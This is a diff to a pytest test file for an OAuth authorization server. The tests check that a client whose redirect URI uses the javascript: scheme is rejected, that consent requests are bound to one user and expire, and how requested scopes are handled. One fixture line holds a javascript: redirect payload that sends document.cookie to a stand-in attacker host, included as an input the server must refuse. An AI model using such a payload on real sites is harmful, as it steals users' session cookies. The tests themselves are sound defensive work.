@@ -38,6 +38,13 @@ METADATA = {
     "redirect_uris": ["http://127.0.0.1/callback"],
     "token_endpoint_auth_method": "none",
 }
+# Lists a script URI beside a real one: only the real one may ever be used.
+SCRIPT_CLIENT_ID = "https://script.example/oauth/metadata.json"
+SCRIPT_REDIRECT = "javascript:fetch('https://evil.example/'+document.cookie)//"
+SCRIPT_METADATA = {
+    "client_id": SCRIPT_CLIENT_ID,
+    "redirect_uris": [SCRIPT_REDIRECT, "https://script.example/cb"],
+}
 ORIGIN = {"Origin": "http://testserver"}
 LEARNER = AuthIdentity(
     issuer="https://issuer.example.test",
@@ -66,7 +73,7 @@ class StubOAuthClient:
 @pytest.fixture
 def app() -> FastAPI:
     app = create_app()
-    fetcher = FakeFetcher({CLIENT_ID: METADATA})
+    fetcher = FakeFetcher({CLIENT_ID: METADATA, SCRIPT_CLIENT_ID: SCRIPT_METADATA})
     app.dependency_overrides[oauth.get_metadata_fetcher] = lambda: fetcher
     return app
 
@@ -354,6 +361,82 @@ async def test_an_unlisted_redirect_or_unknown_client_is_never_redirected_to(
     assert evil.headers["location"] == "/connect?error=invalid_redirect"
     assert unknown.headers["location"] == "/connect?error=invalid_client"
     assert not_a_url.headers["location"] == "/connect?error=invalid_client"
+
+
+@pytest.mark.anyio
+async def test_a_script_redirect_never_reaches_the_consent_page(app: FastAPI) -> None:
+    # The consent page navigates to the redirect URI after Connect *or*
+    # Cancel, so a ``javascript:`` one would run in Aleph's origin.
+    _, challenge = _pkce()
+    async with _client(app) as browser:
+        await browser.get("/auth/callback")
+        script = await browser.get(
+            "/oauth/authorize",
+            params=_params(
+                challenge, client_id=SCRIPT_CLIENT_ID, redirect_uri=SCRIPT_REDIRECT
+            ),
+        )
+        nothing_parked = await browser.get("/api/v1/oauth/consent")
+    assert script.status_code == 303
+    assert script.headers["location"] == "/connect?error=invalid_redirect"
+    assert nothing_parked.status_code == 404
+
+
+@pytest.mark.anyio
+async def test_a_parked_request_is_only_for_its_learner_and_expires(
+    app: FastAPI, monkeypatch: pytest.MonkeyPatch
+) -> None:
+    _, challenge = _pkce()
+    async with _client(app) as browser:
+        shown = await _to_consent(browser, challenge)
+        # Someone else signs in on this browser without signing out first.
+        other = AuthIdentity(
+            issuer=LEARNER.issuer,
+            subject="other",
+            username="other",
+            display_name="Other",
+            email="other@example.com",
+        )
+        monkeypatch.setattr("aleph.routers.auth.fetch_identity", lambda *_a: other)
+        await browser.get("/auth/callback")
+        as_other = await browser.get("/api/v1/oauth/consent")
+        approve_as_other = await browser.post(
+            "/api/v1/oauth/consent",
+            json={"id": shown["id"], "approve": True},
+            headers=ORIGIN,
+        )
+    assert as_other.status_code == 404
+    assert approve_as_other.status_code == 404
+
+    monkeypatch.setattr("aleph.routers.oauth.CONSENT_TTL_SECONDS", -1)
+    async with _client(app) as browser:
+        stale = await _to_consent_status(browser, challenge)
+    assert stale == 404
+
+
+async def _to_consent_status(browser: AsyncClient, challenge: str) -> int:
+    await browser.get("/auth/callback")
+    parked = await browser.get("/oauth/authorize", params=_params(challenge))
+    assert parked.headers["location"] == "/connect"
+    return (await browser.get("/api/v1/oauth/consent")).status_code
+
+
+@pytest.mark.anyio
+async def test_a_client_asking_for_offline_access_too_still_connects(
+    app: FastAPI,
+) -> None:
+    _, challenge = _pkce()
+    async with _client(app) as browser:
+        await browser.get("/auth/callback")
+        resp = await browser.get(
+            "/oauth/authorize",
+            params=_params(challenge, scope="mcp offline_access"),
+        )
+        other = await browser.get(
+            "/oauth/authorize", params=_params(challenge, scope="mcp admin")
+        )
+    assert resp.headers["location"] == "/connect"
+    assert _query(other.headers["location"])["error"] == "invalid_scope"
 
 
 @pytest.mark.anyio
